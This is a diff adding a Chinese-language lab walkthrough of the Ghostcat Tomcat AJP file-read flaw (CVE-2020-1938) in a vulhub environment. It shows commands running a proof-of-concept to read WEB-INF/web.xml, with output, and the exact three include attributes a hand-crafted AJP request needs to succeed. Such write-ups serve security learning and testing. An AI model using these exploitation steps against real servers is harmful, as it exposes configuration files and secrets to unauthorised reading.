@@ -4413,6 +4413,42 @@ python3 ajpShooter.py http://target:8080 8009 /WEB-INF/web.xml read
 
 判断依据：返回体里出现 `web-app`、`servlet-mapping` 这类 XML 结构，说明文件确实被读出来了。读到文件就已经成立，`eval` 模式（把文件当 JSP 执行）不在本文范围，也不要在这里试。
 
+## 实测：vulhub 场景自带的 poc.py 就能读
+
+环境：vulhub `tomcat/CVE-2020-1938`，Tomcat 9.0.30，8009 是 AJP。**不用去 GitHub 找工具，场景目录里就有 `poc.py`**：
+
+```bash
+$ cd /root/vulhub/tomcat/CVE-2020-1938 && docker compose up -d
+$ python3 poc.py 192.168.31.248 -p 8009 -f WEB-INF/web.xml
+Getting resource at ajp13://192.168.31.248:8009/asdf
+----------------------------
+<?xml version="1.0" encoding="UTF-8"?>
+<!--
+ Licensed to the Apache Software Foundation (ASF) under one or more
+  contributor license agreements...
+```
+
+`WEB-INF/web.xml` 直接读出来了——这是部署描述符，正常只能由容器内部读取。
+
+### 我在这里踩的坑：少一个属性就是 500
+
+第一次自己手写 AJP 包，只带了两个 include 属性：
+
+```python
+javax.servlet.include.path_info      = /WEB-INF/web.xml
+javax.servlet.include.servlet_path   = /
+```
+
+结果收到 2066 字节的响应，状态码 **500**，什么也没读到。对照 `poc.py` 才发现要**三个**：
+
+```python
+javax.servlet.include.request_uri    = /
+javax.servlet.include.path_info      = /WEB-INF/web.xml
+javax.servlet.include.servlet_path   = /
+```
+
+补上 `request_uri` 之后立刻能读。**判据提示：AJP 有响应但状态 500、body 里是 Tomcat 错误页，八成是属性不全，不是端口不对。** 端口不对的话连连接都建不起来。
+
 ## 只有 Metasploit 时
 
 MSF 自带同名模块，不用 clone 脚本：
